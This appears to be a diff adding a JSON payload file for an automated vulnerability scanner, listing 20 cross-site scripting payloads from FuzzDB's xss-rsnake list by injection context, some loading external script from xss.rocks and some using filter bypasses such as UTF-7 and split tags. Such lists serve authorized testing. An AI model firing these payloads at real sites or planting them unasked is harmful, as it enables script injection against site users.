@@ -1,0 +1,160 @@
+{
+  "metadata": {
+    "version": "1.1",
+    "description": "XSS payloads for automated vulnerability testing",
+    "total_payloads": 20,
+    "techniques": ["reflected", "attribute", "event", "script_context"],
+    "source": "Single standard source: FuzzDB xss-rsnake",
+    "source_urls": [
+      "https://raw.githubusercontent.com/fuzzdb-project/fuzzdb/master/attack/xss/xss-rsnake.txt"
+    ],
+    "curation_notes": "Canonical subset selected from FuzzDB xss-rsnake, keeping non-destructive proof-of-concept payloads suitable for authorized lab testing.",
+    "last_reviewed": "2026-04-15"
+  },
+  "payloads": {
+    "reflected": {
+      "description": "Reflected XSS payloads that test HTML context output encoding",
+      "detection_method": "Detect payload reflection and script-capable tags in response body",
+      "payloads": [
+        {
+          "id": "XSS-REF-001",
+          "payload": "<SCRIPT>alert('XSS');</SCRIPT>",
+          "description": "Classic script tag injection from xss-rsnake",
+          "expected_behavior": "Script tag is reflected unsanitized"
+        },
+        {
+          "id": "XSS-REF-002",
+          "payload": "<SCRIPT SRC=http://xss.rocks/xss.js></SCRIPT>",
+          "description": "External script source vector from xss-rsnake",
+          "expected_behavior": "Script tag structure appears in response"
+        },
+        {
+          "id": "XSS-REF-003",
+          "payload": "<IMG SRC=javascript:alert('XSS')>",
+          "description": "Image javascript URI vector",
+          "expected_behavior": "javascript: URI reflected without sanitization"
+        },
+        {
+          "id": "XSS-REF-004",
+          "payload": "<SCRIPT/XSS SRC=\"http://xss.rocks/xss.js\"></SCRIPT>",
+          "description": "Malformed script tag bypass variant",
+          "expected_behavior": "Script-like payload reflected as active markup"
+        },
+        {
+          "id": "XSS-REF-005",
+          "payload": "<IFRAME SRC=\"javascript:alert('XSS');\"></IFRAME>",
+          "description": "IFrame javascript URI injection",
+          "expected_behavior": "iframe source remains unsafe in output"
+        }
+      ]
+    },
+    "attribute": {
+      "description": "Attribute injection payloads for quoted and unquoted contexts",
+      "detection_method": "Detect quote break-outs and dangerous attributes in rendered HTML",
+      "payloads": [
+        {
+          "id": "XSS-ATT-001",
+          "payload": "<BASE HREF=\"javascript:alert('XSS');//\">",
+          "description": "Base href javascript scheme injection",
+          "expected_behavior": "Base tag with javascript scheme is reflected"
+        },
+        {
+          "id": "XSS-ATT-002",
+          "payload": "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0;url=javascript:alert('XSS');\">",
+          "description": "Meta refresh javascript URI vector",
+          "expected_behavior": "refresh content remains unsafe"
+        },
+        {
+          "id": "XSS-ATT-003",
+          "payload": "<TABLE BACKGROUND=\"javascript:alert('XSS')\">",
+          "description": "Background attribute javascript URI",
+          "expected_behavior": "attribute-based javascript URI reflected"
+        },
+        {
+          "id": "XSS-ATT-004",
+          "payload": "<DIV STYLE=\"background-image: url(javascript:alert('XSS'))\">",
+          "description": "Inline CSS javascript URL payload",
+          "expected_behavior": "style URL context remains unsafe"
+        },
+        {
+          "id": "XSS-ATT-005",
+          "payload": "<LINK REL=\"stylesheet\" HREF=\"javascript:alert('XSS');\">",
+          "description": "Link tag href javascript URI payload",
+          "expected_behavior": "href javascript scheme appears unneutralized"
+        }
+      ]
+    },
+    "event": {
+      "description": "Event-handler focused payloads for interactive elements",
+      "detection_method": "Look for unsafe event handlers and function call sinks in response",
+      "payloads": [
+        {
+          "id": "XSS-EVT-001",
+          "payload": "<BODY ONLOAD=alert('XSS')>",
+          "description": "Body onload event handler payload",
+          "expected_behavior": "onload attribute is reflected unsanitized"
+        },
+        {
+          "id": "XSS-EVT-002",
+          "payload": "<IMG SRC=\"javascript:alert('XSS')\"",
+          "description": "Broken-tag image event vector from xss-rsnake",
+          "expected_behavior": "tag-breaking event vector appears in output"
+        },
+        {
+          "id": "XSS-EVT-003",
+          "payload": "<IMG DYNSRC=\"javascript:alert('XSS')\">",
+          "description": "DYNSRC event-capable media payload",
+          "expected_behavior": "legacy dynamic source attribute reflected"
+        },
+        {
+          "id": "XSS-EVT-004",
+          "payload": "<IMG LOWSRC=\"javascript:alert('XSS')\">",
+          "description": "LOWSRC legacy attribute vector",
+          "expected_behavior": "legacy low source attribute remains unsafe"
+        },
+        {
+          "id": "XSS-EVT-005",
+          "payload": "<BGSOUND SRC=\"javascript:alert('XSS');\">",
+          "description": "BGSOUND javascript source payload",
+          "expected_behavior": "event-capable tag with javascript URI reflected"
+        }
+      ]
+    },
+    "script_context": {
+      "description": "Payloads for breaking out of JavaScript string contexts",
+      "detection_method": "Detect script break-outs and unsafe JS sinks in response source",
+      "payloads": [
+        {
+          "id": "XSS-SCR-001",
+          "payload": "\";alert('XSS');//",
+          "description": "Script string break-out from xss-rsnake style",
+          "expected_behavior": "inline JS termination and alert sequence reflected"
+        },
+        {
+          "id": "XSS-SCR-002",
+          "payload": "<SCRIPT>a=/XSS/",
+          "description": "Script block parser confusion vector",
+          "expected_behavior": "script context remains unescaped"
+        },
+        {
+          "id": "XSS-SCR-003",
+          "payload": "<SCRIPT>document.write(\"<SCRI\");</SCRIPT>PT SRC=\"xss.rocks/xss.js\"></SCRIPT>",
+          "description": "Split script tag reassembly payload",
+          "expected_behavior": "script reconstruction appears in source"
+        },
+        {
+          "id": "XSS-SCR-004",
+          "payload": "</HEAD>+ADw-SCRIPT+AD4-alert('XSS');+ADw-/SCRIPT+AD4-",
+          "description": "UTF-7 encoded script context payload",
+          "expected_behavior": "encoded script markers are not neutralized"
+        },
+        {
+          "id": "XSS-SCR-005",
+          "payload": "<SCRIPT a=\"\">\" SRC=\"http://xss.rocks/xss.js\"></SCRIPT>",
+          "description": "Attribute-confused script tag payload",
+          "expected_behavior": "script tag with malformed attributes reflected"
+        }
+      ]
+    }
+  }
+}
